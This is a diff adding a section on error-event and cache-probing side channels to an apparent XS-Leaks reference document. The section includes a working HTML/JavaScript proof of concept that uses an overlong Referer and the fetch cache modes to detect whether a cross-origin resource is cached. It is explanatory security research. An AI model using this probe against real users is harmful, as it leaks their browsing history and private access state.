@@ -21,6 +21,51 @@ history.length; // leaks if there was a javascript/meta-refresh redirect
 
 For most HTML elements that load subresources have error events that are triggered in the case of a response error (eg, error 500, 404, etc) as well as parsing errors.
 
+One can abuse this, in two ways:
+1. By checking if a user has access to a specific resource ([example](https://hackerone.com/reports/329957)).
+1. By checking if a user has loaded a specific resource in the past (by forcing an HTTP error unless the resource is cached).
+
+#### Cache and Error Events
+
+One way to "force" an error when fetching a subresource (unless cached), is by forcing the server to reject the request based on data that isn't part of the cache key. There are several ways to do this, for example:
+1. If the server has a Web Application Firewall, one can trigger a false positive (for example, one could try to force the server to trigger DoS protection by doing many network requests in a short period of time).
+1. If the server has a limit on the size of an HTTP Request, one can set a very long HTTP Referrer, so that when the URL is requested, the server rejects it.
+
+Since the browser would only issue an HTTP request if there isn't something already in the cache, then one can notice that:
+* If the image/script/css loads without errors, then that **must** mean that it comes from the cache.
+* Otherwise, it must have come from the network (_Note that one can also use timing to figure this out._)
+
+Cache probing is a [well known attack](https://dbaron.org/mozilla/visited-privacy#limits), and some browsers have been looking into having [separate cache storage](http://crbug.com/910708) for each origin, but no other solution is currently available.
+
+For demonstration purposes, here is some example code using overlong HTTP referrer and [Request.cache](https://developer.mozilla.org/en-US/docs/Web/API/Request/cache).
+```html
+<iframe id=f></iframe>
+<script>
+(async ()=>{
+  let url = 'https://otherwebsite.com/logo.jpg';
+  // Evict this from the cache (force an error).
+  history.replaceState(1,1,Array(16e3));
+  await fetch(url, {cache: 'reload', mode: 'no-cors'});
+  // Load the other page (you can also use <link rel=prerender>)
+  // Note that index.html must have <img src=logo.jpg>
+  history.replaceState(1,1,'');
+  f.src = 'http://otherwebsite.com/index.html';
+  await new Promise(r=>{f.onload=r;});
+  // Check if the image was loaded.
+  // For better accuracy, use a service worker with {cache: 'force-cache'}
+  history.replaceState(1,1,Array(16e3));
+  let img = new Image();
+  img.src = url;
+  try {
+    await new Promise((r, e)=>{img.onerror=e;img.onload=r;});
+    alert('Resource was cached'); // Otherwise it would have errored out
+  } catch(e) {
+    alert('Resource was not cached'); // Otherwise it would have loaded
+  }
+})();
+</script>
+```
+
 ### Media Size
 
 Images, Videos, Audio and a few other resources allow for measuring their duration (in the case for video and audio) and size (for images).
